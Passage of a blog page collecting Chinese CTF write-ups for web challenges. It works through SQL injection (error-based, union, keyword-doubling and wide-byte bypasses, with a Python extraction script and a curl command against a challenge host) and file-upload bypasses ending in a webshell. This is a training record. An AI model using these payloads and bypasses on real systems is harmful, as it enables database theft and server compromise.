+<pre><code> $des = $_GET['road'] . &quot;/&quot; . rand(10, 99) . date(&quot;YmdHis&quot;) . &quot;.&quot; . $ext; 
+</code></pre>
+<p>这总可以上传一个<code>1.jpg</code>文件再构造road为<code>upload/1.php%00;.txt</code>来使保存的文件为<code>1.php</code></p>
+<p><img alt="image-20260604180813782" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260604180813782.png" /></p>
+<h4>双写后缀</h4>
+<pre><code class="language-php">$name = basename($_FILES['file']['name']);
+$blacklist = array(&quot;php&quot;, &quot;php5&quot;, &quot;php4&quot;, &quot;php3&quot;, &quot;phtml&quot;, &quot;pht&quot;, &quot;jsp&quot;, &quot;jspa&quot;, &quot;jspx&quot;, &quot;jsw&quot;, &quot;jsv&quot;, &quot;jspf&quot;, &quot;jtml&quot;, &quot;asp&quot;, &quot;aspx&quot;, &quot;asa&quot;, &quot;asax&quot;, &quot;ascx&quot;, &quot;ashx&quot;, &quot;asmx&quot;, &quot;cer&quot;, &quot;swf&quot;, &quot;htaccess&quot;, &quot;ini&quot;);
+$name = str_ireplace($blacklist, &quot;&quot;, $name);
+</code></pre>
+<p>发现只是将文件后缀中的<strong>php</strong>替换成<strong>空字符</strong>，所以只需要上传一个<code>.pphphp</code>文件即可</p>
+<p>因为中间的php被替换成<strong>空字符</strong>后后缀为<code>.php</code></p>
+<h4>文件后缀</h4>
+<p>如果服务器不能上传<code>.php</code>文件，可以尝试上传<code>.phtml</code>文件，<code>.phtml</code>文件在一些服务器也会<strong>==当成<code>.php</code>文件执行==</strong></p>
+<p>可以尝试<strong><code>php1、php2、php3、phtml、ashx</code></strong>等</p>
+            </div>
+        </section>
+        <section id="src-1">
+            <h2 class="board-src-title">CTF 赛题 WriteUp 合集</h2>
+            <p class="board-src-note">EasySQL/LoveSQL/BabySQL/随便注/BabySQli/Hardsql + ACTF Upload</p>
+            <div class="content md-body">
+<h2>sql注入</h2>
+<h3>极客大挑战2019EasySQL</h3>
+<p>方法一，用万能公式</p>
+<p><img alt="image-20260522153705835" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522153705835.png" /></p>
+<p><img alt="image-20260522153737015" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522153737015.png" /></p>
+<p>方法二，查看回显位，若有回显则找数据库(或者跳过这一步，直接去下面那条database（）找表，updatexml和'~'可以换的，具体看题过滤了那些字符)</p>
+<p><img alt="image-20260522153852644" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522153852644.png" /></p>
+<p>发现一直是这个页面，尝试报错注入。</p>
+<p>' or updatexml(1,concat('~',(select database())),3)#                 //爆出数据库</p>
+<p><img alt="image-20260522154137499" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522154137499.png" /></p>
+<p>' or updatexml(1,concat('~',(select group_concat(table_name) from information_schema.tables where table_schema=database())),3)#                                              //爆出数据库中的表</p>
+<p><img alt="image-20260522154328599" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522154328599.png" /></p>
+<p>' or updatexml(1,concat('~',(select group_concat(column_name) from information_schema.columns where table_schema=database() and table_name='geekuser')),3)#                       //爆出表中的列元素</p>
+<p><img alt="image-20260522154505495" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522154505495.png" /></p>
+<p>' or updatexml(1,concat('~',(select substr(group_concat(username,'@',password limit 0,1),1,32) from geekuser)),3)#</p>
+<p><img alt="image-20260522155524696" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522155524696.png" /></p>
+<p>' or updatexml(1,concat('~',(select substr(group_concat(username,'@',password limit 0,1),32,32) from geekuser)),3)#</p>
+<p><img alt="image-20260522155741856" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522155741856.png" /></p>
+<p>报错注入中的updatexml一次只能查看32个字节的数据，所以分两部分查看username和password ，并且得用limit去限制在第一个行username和password里面</p>
+<p>最后得出来一个username：in_fact 和 password：This_question_is_very_simple。然后用这个登陆获得flag。</p>
+<p><img alt="image-20260522155951350" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522155951350.png" /></p>
+<p><img alt="image-20260522155944690" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522155944690.png" /></p>
+<h3>极客大挑战2019LoveSQL</h3>
+<p>先查看回显位，' union select 1,2,3#，发现2，3都是回显位，然后用union联合注入</p>
+<p><img alt="image-20260522161945034" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522161945034.png" /></p>
+<p>爆数据库</p>
+<p>' union select 1,(select database()),3#</p>
+<p><img alt="image-20260522162113717" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522162113717.png" /></p>
+<p>爆表</p>
+<p>' union select 1,(select group_concat(table_name) from information_schema.tables where table_schema=database()),3#</p>
+<p><img alt="image-20260522162246865" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522162246865.png" /></p>
+<p>爆列</p>
+<p>' union select 1,(select group_concat(column_name) from information_schema.columns where table_schema=database() and table_name='l0ve1ysq1'),3#</p>
+<p>爆数据</p>
+<p>' union select 1,2,(select group_concat(password) from l0ve1ysq1)#</p>
+<p><img alt="image-20260522162923594" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522162923594.png" /></p>
+<h3>极客大挑战2019BabySQL</h3>
+<p>找到注入点</p>
+<p><img alt="image-20260611185432435" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611185432435.png" /></p>
+<p><img alt="image-20260611185417745" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611185417745.png" /></p>
+<p>然后爆字段数</p>
+<p>/check.php?username=admin&amp;password=2&#39; order by 3--+</p>
+<p><img alt="image-20260611185531296" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611185531296.png" /></p>
+<p>发现or和by被过滤，都双写绕过</p>
+<p><img alt="image-20260611185523181" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611185523181.png" /></p>
+<p>/check.php?username=admin&amp;password=2' oorrder bbyy 3#                   //可以看出字段数是三</p>
+<p><img alt="image-20260611185805083" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611185805083.png" /></p>
+<p>然后查看回显位</p>
+<p>/check.php?username=admin&amp;password=2' union select 1,2,3#</p>
+<p><img alt="image-20260611190032683" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611190032683.png" /></p>
+<p>发现union和select被过滤，用同样的方法绕过，发现回显位</p>
+<p>/check.php?username=admin&amp;password=2' ununionion seleselectct 1,2,3#</p>
+<p><img alt="image-20260611190013622" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611190013622.png" /></p>
+<p>爆表名（这里的from和where被过滤）</p>
+<p>1' uniunionon selselectect 1,2,(selselectect group_concat(table_name) frfromom infoorrmation_schema.tables whewherere table_schema='geek')#</p>
+<p><img alt="image-20260611191255552" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611191255552.png" /></p>
+<p>爆列名</p>
+<p>1' uniunionon selselectect 1,2,(selselectect group_concat(column_name) frfromom infoorrmation_schema.columns whewherere table_name='b4bsql')#</p>
+<p><img alt="image-20260611191346436" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611191346436.png" /></p>
+<p>爆数据</p>
+<p>1' uniunionon selselectect 1,2,(selselectect group_concat(username,passwoorrd) frfromom b4bsql)#</p>
+<p><img alt="image-20260611191622779" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260611191622779.png" /></p>
+<h3>强网杯随便注</h3>
+<p><img alt="image-20260522163903360" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522163903360.png" /></p>
+<p><img alt="image-20260522163919841" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522163919841.png" /></p>
+<p>可以看出闭合方式是1',接着查询列数</p>
+<p><img alt="image-20260522164050902" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522164050902.png" /></p>
+<p><img alt="image-20260522164124129" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522164124129.png" /></p>
+<p>发现有两列，然后用联合注入，发现select被过滤</p>
+<p>1'; show tables;#                //获得两个表名</p>
+<p><img alt="image-20260522164828141" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522164828141.png" /></p>
+<p>1'; show columns from <code>1919810931114514</code>;#           //获得列名</p>
+<p><img alt="image-20260522165925665" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522165925665.png" /></p>
+<p>可以看到<code>flag</code>在<code>1919810931114514</code>表中的第一列，1'; handler <code>1919810931114514</code> open; handler <code>1919810931114514</code> read first; --+                                                                             //查看第一列获得flag</p>
+<p><img alt="image-20260610102314350" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260610102314350.png" /></p>
+<p><strong>handler是 MySQL/MariaDB 中能够直接读取表数据的语句，无需使用 SELECT。</strong></p>
+<h3>GXYCTF2019BabySQli</h3>
+<p>回显sql报错，是一个注入点</p>
+<p><img alt="image-20260527115837103" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527115837103.png" /></p>
+<p><img alt="image-20260527115817150" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527115817150.png" /></p>
+<p>然后爆字段数</p>
+<p><img alt="image-20260522190416189" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522190416189.png" /></p>
+<p><img alt="image-20260522190427391" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522190427391.png" /></p>
+<p><img alt="image-20260522191102269" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522191102269.png" /></p>
+<p>然后可以看出字段数是3，然后用union联合注入尝试回显。</p>
+<p>1' union select 1,2,3#发现源码中有一串代码，然后去解码</p>
+<p><img alt="image-20260522191253358" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522191253358.png" /></p>
+<p>解出来select * from where usrname = '$name',说明数据在名字为用户名为name的里面</p>
+<p><img alt="image-20260522191456169" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260522191456169.png" /></p>
+<p>上面也知道一共有三列，然后用union select来创建一个临时账号</p>
+<p>1' union select 1,'admin','123'#</p>
+<p><img alt="image-20260527120036181" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527120036181.png" /></p>
+<p><img alt="image-20260527212012931" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527212012931.png" /></p>
+<p>发现还是没有成功，说明被加密了</p>
+<p>然后查看它的源码第46行，得出密码被md5加密，加密后的密码与我们自己创建密码的一样，获得flag，所以创建临时账号的时候，给最后一个密码加密一下就行，也就是给1md5加密</p>
+<p><img alt="image-20260527115307670" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527115307670.png" /></p>
+<p>1' union select 1,'admin','202cb962ac59075b964b07152d234b70'#</p>
+<p><img alt="image-20260527212042898" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527212042898.png" /></p>
+<p><img alt="image-20260527212140772" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527212140772.png" /></p>
+<p>获得flag</p>
+<p><img alt="image-20260527212227567" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527212227567.png" /></p>
+<h3>极客大挑战2019Hardsql</h3>
+<p>尝试用万能密码，发现不可以</p>
+<p>?username=1' or 1=1#&amp;password=1</p>
+<p><img alt="image-20260526233051389" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260526233051389.png" /></p>
+<p>而且输入什么都是这个页面，尝试报错注入。这里面的空格和and被过滤，and用^替代</p>
+<p>爆出库名</p>
+<p>/check.php?username=1'^extractvalue(1,(concat('~',(select(database())))))#&amp;password=1</p>
+<p><img alt="image-20260526233538643" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260526233538643.png" /></p>
+<p>报表名</p>
+<p>/check.php?username=1'^extractvalue(1,(concat('~',(select(group_concat(table_name))from(information_schema.tables)where(table_schema)like('geek')))))#&amp;password=1</p>
+<p><img alt="image-20260526235117745" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260526235117745.png" /></p>
+<p>爆出列名</p>
+<p>/check.php?username=1'^extractvalue(1,(concat('~',(select(group_concat(column_name))from(information_schema.columns)where(table_name)like('H4rDsq1')))))#c</p>
+<p><img alt="image-20260526235409542" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260526235409542.png" /></p>
+<p>爆出数据</p>
+<p>/check.php?username=1'^extractvalue(1,(concat('~',(select(group_concat(username,password))from(H4rDsq1)))))#&amp;password=1</p>
+<p><img alt="image-20260526235525465" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260526235525465.png" /></p>
+<p>发现flag在password这个里面，但是只能查看部分flag，用substr去分部分查看，发现substr也被过滤，用right函数。</p>
+<p>1'^extractvalue(1,(concat('~',(select(right(password,25))from(H4rDsq1)))))#</p>
+<p><img alt="image-20260527000055210" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260527000055210.png" /></p>
+<p>然后与第一部分相加，重复部分删去，得到最终flag</p>
+<p>flag{f6c13795-7688-4bbb-acbd-719c2de3d13b}</p>
+<p><strong><code>RIGHT()</code> 函数的作用是：从一个字符串的末尾（右侧）提取指定数量的字符。</strong></p>
+<p><strong>-- 提取最后 3 个字符</strong>
+<strong>SELECT RIGHT('Hello World', 3);  -- 结果：'rld'</strong></p>
+<p><strong>-- 从列中提取数据</strong>
+<strong>SELECT RIGHT(phone_number, 4) FROM customers;  -- 提取电话号码最后4位</strong></p>
+<p><strong>-- 结合 WHERE 条件使用</strong>
+<strong>SELECT * FROM users</strong> 
+<strong>WHERE RIGHT(email, 4) = '.com';  -- 查找邮箱以 .com 结尾的用户</strong></p>
+<h3>[SWPUCTF 2021 新生赛]sql</h3>
+<p>在源码里面找到参数</p>
+<p><img alt="image-20260529175815477" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529175815477.png" /></p>
+<p>通过报错找到闭合方式和注入点</p>
+<p><img alt="image-20260529175549257" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529175549257.png" /></p>
+<p>发现#号被过滤，用URL编码%23代替</p>
+<p><img alt="image-20260529175709929" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529175709929.png" /></p>
+<p>然后查看列数</p>
+<p><img alt="image-20260529180400957" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529180400957.png" /></p>
+<p>发现空格也没过滤了，用/**/来代替</p>
+<p><img alt="image-20260529180538679" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529180538679.png" /></p>
+<p>发现有回显，接着报库名，列名和最终的数据</p>
+<p>此时发现=也被过滤了，那就用like来代替</p>
+<p><img alt="image-20260529180759290" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529180759290.png" /></p>
+<p>爆出库名</p>
+<p><img alt="image-20260529180910331" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529180910331.png" /></p>
+<p>爆出列名</p>
+<p><img alt="image-20260529181026883" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529181026883.png" /></p>
+<p>爆出最终的flag，发现只有一半，然后用substr()和right()这两个函数，发现都被过滤，所以尝试用mid函数</p>
+<p>?wllm=-1%27/<strong>/union/</strong>/select/<strong>/1,2,(select/</strong>/mid(group_concat(flag),1,20)from(LTLT_flag))%23</p>
+<p><img alt="image-20260529181815811" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529181815811.png" /></p>
+<p>?wllm=-1%27/<strong>/union/</strong>/select/<strong>/1,2,(select/</strong>/mid(group_concat(flag),21,20)from(LTLT_flag))%23</p>
+<p><img alt="image-20260529181844556" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529181844556.png" /></p>
+<p>?wllm=-1%27/<strong>/union/</strong>/select/<strong>/1,2,(select/</strong>/mid(group_concat(flag),41,20)from(LTLT_flag))%23</p>
+<p><img alt="image-20260529181912754" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260529181912754.png" /></p>
+<p><strong>mid截取，通过第一次得到的flag长度发现因为回显只能有20个</strong></p>
+<h2>文件上传</h2>
+<h3>ACTF2020新生赛Upload</h3>
+<p>先尝试上传一个txt文件发现只能上传jpg、png、gif结尾的图片</p>
+<p><img alt="image-20260521184047099" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521184047099.png" /></p>
+<p>然后随便上传一个图片，会发现上传成功</p>
+<p><img alt="image-20260521190308204" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521190308204.png" /></p>
+<p>然后猜测可能是文件头绕过</p>
+<p>gif的文件头为<strong>GIF89</strong>，上传一个图片马12.jpg，然后抓包修改</p>
+<p><img alt="image-20260521190847694" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521190847694.png" /></p>
+<p><img alt="image-20260521191254598" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521191254598.png" />将.jpg修改成.phtml，骗过服务端检查，然后把修改后的数据包发送，发现成功上传并且获得上传文件路径</p>
+<p><img alt="image-20260521191353131" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521191353131.png" /></p>
+<p>最后用蚁剑连接，发现其根目录下有flag。</p>
+<p><img alt="image-20260521191418315" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521191418315.png" /></p>
+<p><img alt="image-20260521191439651" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521191439651.png" /></p>
+<p><img alt="image-20260521191449208" src="C:\Users\ASUS\AppData\Roaming\Typora\typora-user-images\image-20260521191449208.png" /></p>
+<p>最后一句话总结：<strong>这是“图片马 + 抓包改包绕过”的组合拳：用图片头骗过文件类型检测，用改包改后缀骗过后缀名检测，最终上传可执行的 webshell。</strong></p>
+<h4></h4>
+            </div>
+        </section>
+        <section id="src-2">
+            <h2 class="board-src-title">LitCTF-ezsql 题解</h2>
+            <p class="board-src-note">宽字节绕过、判断列数、数据提取与关键技巧</p>
+            <div class="content md-body">
+<hr />
+<p>title: "LitCTF-ezsql"
+ctf: "LitCTF"
+date: 2026-07-20
+category: web
+difficulty: easy
+points: null
+flag_format: "flag{...}"</p>
+<hr />
+<h1>LitCTF-ezsql</h1>
+<h2>题目概述</h2>
+<p>一道经典的宽字节注入（GBK 编码）题目。后端使用 <code>addslashes()</code> 对单引号进行转义，但数据库连接使用 GBK 编码，导致可以通过构造特定字节序列绕过转义。</p>
+<h2>解题过程</h2>
+<h3>1. 确认注入点与宽字节绕过</h3>
+<p>首页 <code>/query?id=</code> 接受一个 id 参数。直接输入 <code>1'</code> 被正常转义无报错，但使用 <code>%df%27</code>（即 <code>\xdf'</code>）触发 SQL 语法错误，说明宽字节注入可行。</p>
+<p>原理：<code>addslashes()</code> 在 <code>'</code> 前加 <code>\</code>（<code>0x5c</code>），变成 <code>\'</code>。但 <code>%df%5c</code> 在 GBK 编码中恰好构成汉字「運」，反斜杠被"吃掉"，单引号成功逃逸。</p>
+<h3>2. 判断列数与关键词绕过</h3>
+<p><code>ORDER BY 5</code> 正常，<code>ORDER BY 6</code> 报错 → 5 列。</p>
+<p>直接使用 <code>union select</code> 服务器会超时（可能被拦截），用 <code>union/**/select</code> 绕过。</p>
+<h3>3. 数据提取</h3>
+<pre><code class="language-python">import requests
+import re
+
+URL = &quot;http://challenge.cyclens.tech:30155/query&quot;
+
+def query(sql):
+    &quot;&quot;&quot;宽字节注入：%df 吃掉 addslashes 的反斜杠，/**/ 绕过 union select 过滤&quot;&quot;&quot;
+    payload = f&quot;1%df%27 {sql} %23&quot;  # %df%27 = 宽字节绕过, %23 = #
+    params = {&quot;id&quot;: payload}
+    r = requests.get(URL, params=params)
+    tds = re.findall(r'&lt;td&gt;(.*?)&lt;/td&gt;', r.text)
+    return tds[5:]  # 跳过原始查询结果的第一行
+
+# 数据库名
+print(&quot;数据库:&quot;, query(&quot;union/**/select database(),2,3,4,5&quot;))
+
+# 表名
+print(&quot;表:&quot;, query(&quot;union/**/select group_concat(table_name),2,3,4,5 from information_schema.tables where table_schema=database()&quot;))
+
+# flag_store 表的列
+print(&quot;列:&quot;, query(&quot;union/**/select group_concat(column_name),2,3,4,5 from information_schema.columns where table_name=0x666c61675f73746f7265&quot;))
+
+# 拿 flag
+print(&quot;Flag:&quot;, query(&quot;union/**/select id,flag,3,4,5 from flag_store&quot;))
+</code></pre>
+<h3>4. 命令行走完</h3>
+<pre><code class="language-bash"># 确认绕过
+curl -s 'http://challenge.cyclens.tech:30155/query?id=1%df%27%20union/**/select%20id,flag,3,4,5%20from%20flag_store%23'
+</code></pre>
+<h2>Flag</h2>
+<pre><code>flag{6ehgeaas-gzrn-4dk-8gyc-i51cdpbsptbrh}
+</code></pre>
+<h2>关键技巧</h2>
+<ul>
+<li><strong>宽字节注入</strong>：<code>%df%27</code> → GBK 编码下 <code>\</code>（<code>0x5c</code>）被合并为双字节字符，引号逃逸</li>
+<li><strong>关键词绕过</strong>：<code>union/**/select</code> 代替 <code>union select</code></li>
+<li><strong>引号绕过</strong>：用十六进制 <code>0x666c61675f73746f7265</code> 代替字符串 <code>'flag_store'</code>，避免内部引号被转义</li>
+</ul>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
